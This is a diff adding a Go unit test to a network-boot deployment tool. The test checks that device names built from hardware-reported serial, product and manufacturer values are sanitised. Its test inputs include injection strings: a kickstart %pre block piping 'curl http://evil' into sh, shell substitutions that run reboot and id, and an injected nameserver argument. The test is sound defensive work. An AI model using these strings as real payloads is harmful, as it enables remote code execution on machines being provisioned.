@@ -1,6 +1,7 @@
 package deployment
 
 import (
+	"strings"
 	"testing"
 
 	"bootimus/internal/models"
@@ -167,5 +168,28 @@ func TestEligibleAndPlanPreserveHumanChoices(t *testing.T) {
 	named := Plan(&models.Client{MACAddress: f.MAC, Name: "kept"}, rule, f)
 	if named.Name != "" {
 		t.Errorf("an existing name must be kept, plan wanted %q", named.Name)
+	}
+}
+
+func TestRenderNameKeepsReportedTextHarmless(t *testing.T) {
+	cases := map[string]string{
+		"x\n%pre\ncurl http://evil | sh\n%end": "x pre curl http-evil sh end",
+		"a$(reboot)`id`;reboot":                "a-reboot-id-reboot",
+		"x --nameserver=1.2.3.4":               "x nameserver-1.2.3.4",
+		"ThinkPad T14s Gen 4":                  "ThinkPad T14s Gen 4",
+		"PF3ABC/12":                            "PF3ABC-12",
+		"Büro Gerät":                           "Büro Gerät",
+		strings.Repeat("a", 200):               strings.Repeat("a", 64),
+	}
+	for reported, want := range cases {
+		f := Facts{MAC: "aa:bb:cc:dd:ee:ff\nreboot", Serial: reported, Product: reported, Manufacturer: reported}
+		for _, field := range []string{"{{SERIAL}}", "{{PRODUCT}}", "{{MANUFACTURER}}"} {
+			if got := RenderName(field, f); got != want {
+				t.Errorf("RenderName(%s) of %q = %q, want %q", field, reported, got, want)
+			}
+		}
+		if got := RenderName("{{MAC}}", f); strings.ContainsAny(got, "\n ") {
+			t.Errorf("the MAC address kept %q", got)
+		}
 	}
 }
